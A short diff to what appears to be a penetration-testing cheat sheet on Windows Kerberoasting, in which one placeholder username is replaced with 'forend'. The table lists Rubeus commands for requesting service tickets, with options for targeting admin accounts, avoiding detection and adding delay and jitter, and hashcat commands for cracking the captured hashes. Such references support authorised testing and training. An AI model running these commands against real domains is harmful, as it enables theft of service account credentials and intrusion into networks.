@@ -264,7 +264,7 @@ WINDOWS KERBEROASTING WORKFLOW
 | **Rubeus Stats** | `.\Rubeus.exe kerberoast /stats /nowrap` |
 | **Rubeus High-Value** | `.\Rubeus.exe kerberoast /ldapfilter:'admincount=1' /nowrap` |
 | **Rubeus OPSEC** | `.\Rubeus.exe kerberoast /rc4opsec /nowrap` |
-| **Rubeus Downgrade** | `.\Rubeus.exe kerberoast /user:<user> /tgtdeleg /nowrap` |
+| **Rubeus Downgrade** | `.\Rubeus.exe kerberoast /user:forend /tgtdeleg /nowrap` |
 | **Rubeus Stealth** | `.\Rubeus.exe kerberoast /delay:5000 /jitter:30 /nowrap` |
 | **Hashcat RC4** | `hashcat -m 13100 hash.txt rockyou.txt` |
 | **Hashcat AES256** | `hashcat -m 19700 hash.txt rockyou.txt` |
